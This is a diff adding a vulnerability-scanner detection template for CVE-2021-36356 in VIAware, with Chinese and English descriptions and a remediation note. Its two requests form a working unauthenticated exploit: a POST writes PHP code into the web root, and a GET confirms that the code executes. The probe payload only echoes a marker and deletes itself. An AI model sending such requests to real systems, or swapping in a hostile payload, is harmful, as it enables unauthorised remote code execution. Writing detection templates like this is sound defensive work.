@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-viaware-writebrowse-upload
+CVEId: "CVE-2021-36356"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/ajaxPages/writeBrowseFilePathAjax.php"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "radioBtnVal=%3C%3Fphp%0Aecho%0Ats7f3a9c2e8b1d4p6;unlink(__FILE__);%3F%3E&associateFileName=%2Fvar%2Fwww%2Fhtml%2Ftest1234.php"
+    AdditionalParams: ''
+    Remark: "radioBtnVal 的 PHP 代码被写入 associateFileName 指定路径"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/test1234.php"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取落盘 PHP，验证代码被执行"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "ts7f3a9c2e8b1d4p6"
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 84
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "VIAware writeBrowseFilePathAjax 任意文件写入致 RCE（探测版）"
+    Description: |
+      VIAware（Creative Software）/ajaxPages/writeBrowseFilePathAjax.php 接口未鉴权，radioBtnVal 参数内容被原样写入 associateFileName 指定的绝对路径（CVE-2021-36356），可写 Web 可解析目录实现代码执行。
+      判定依据（两步取回验证）：第 1 步写入仅回显固定标记 ts7f3a9c2e8b1d4p6 且自删除的 PHP，第 2 步 GET /test1234.php 回取；只有代码真被执行才命中，不残留持久文件。
+    Solution: |
+      升级至修复版本；对该接口做鉴权并固定写入根目录、过滤路径穿越。
+  en:
+    Name: "VIAware writeBrowseFilePathAjax File Write to RCE (Probe)"
+    Description: |
+      The unauthenticated /ajaxPages/writeBrowseFilePathAjax.php endpoint of VIAware writes the radioBtnVal content verbatim to the absolute path given by associateFileName (CVE-2021-36356), enabling code execution in web-parseable directories.
+      Detection (two-step fetch-back): step 1 writes a PHP file that only echoes the marker ts7f3a9c2e8b1d4p6 and self-deletes, step 2 GETs /test1234.php; a hit requires actual code execution and leaves no persistent file.
+    Solution: |
+      Upgrade to a patched release; add auth and pin the write root with traversal filtering.
